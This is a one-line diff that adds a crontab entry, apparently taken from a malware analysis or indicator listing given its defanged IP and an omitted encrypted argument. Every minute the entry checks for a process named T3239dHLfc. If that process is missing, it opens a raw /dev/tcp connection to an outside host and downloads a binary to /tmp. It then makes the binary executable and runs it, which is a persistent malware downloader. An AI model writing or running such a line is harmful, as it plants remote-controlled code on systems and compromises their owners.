@@ -1,0 +1,1 @@
+\n* * * * * if ! ps | grep -v grep | grep -q T3239dHLfc;then exec 6<>/dev/tcp/8.218.26[.]127/60127 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/T3239dHLfc ;fi && chmod +x /tmp/T3239dHLfc && /tmp/T3239dHLfc <argomento_cifrato_omesso>
